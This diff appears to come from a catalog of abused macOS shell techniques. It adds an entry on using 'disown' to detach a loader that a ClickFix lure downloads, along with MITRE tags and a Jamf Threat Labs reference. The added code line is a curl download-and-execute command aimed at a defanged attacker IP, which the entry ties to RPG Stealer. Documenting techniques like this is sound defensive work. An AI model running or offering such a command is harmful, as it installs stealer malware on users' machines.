@@ -22,6 +22,18 @@ example_use_cases:
       - zsh
       - startup
       - lawfulrat
+  - name: Detach a ClickFix-downloaded loader from Terminal
+    description: A ClickFix lure instructs the user to paste a command that downloads a loader with curl, ignoring TLS errors (-k), makes it executable and runs it in the background with output discarded. Ending the line with "& disown" drops the loader from the shell jobs table, so it keeps running after the Terminal session ends. RPG Stealer's loader is fetched this way from the same server that hosts its command-and-control.
+    code: curl -fsSk -o /tmp/chrome hxxps://196.251.107[.]17:8443/d/KvMoFMtZ && chmod +x /tmp/chrome && /tmp/chrome >/dev/null 2>&1 & disown
+    tactics:
+      - Execution
+    techniques:
+      - T1204.002
+      - T1059.004
+    tags:
+      - clickfix
+      - curl
+      - rpg-stealer
 paths:
   - shell built-in command (bash)
   - shell built-in command (zsh)
@@ -37,3 +49,5 @@ resources:
     url: https://www.esentire.com/blog/poseidon-stealer-uses-sora-ai-lure-to-infect-macos
   - name: 'Jamf Threat Labs: LawfulRAT, a Rust-based macOS RAT that labels its remote control sessions as lawful support'
     url: https://www.jamf.com/blog/lawfulrat-macos-rat/
+  - name: 'Jamf Threat Labs: RPG Stealer, a signed macOS stealer and RAT posing as a Chrome updater'
+    url: https://www.jamf.com/blog/rpg-stealer-signed-macos-stealer/
